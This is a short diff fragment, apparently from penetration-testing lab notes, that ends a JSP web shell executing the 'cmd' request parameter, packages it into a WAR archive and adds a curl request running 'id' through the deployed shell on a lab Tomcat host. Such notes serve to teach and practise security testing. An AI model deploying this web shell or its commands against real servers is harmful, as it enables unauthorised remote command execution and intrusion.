@@ -65,4 +65,5 @@ if (request.getParameter("cmd") != null) {
 </pre>
 </BODY></HTML>
 ```
-zip -r backup.war cmd.jsp
+zip -r backup.war cmd.jsp  
+curl http://web01.inlanefreight.local:8180/backup/cmd.jsp?cmd=id
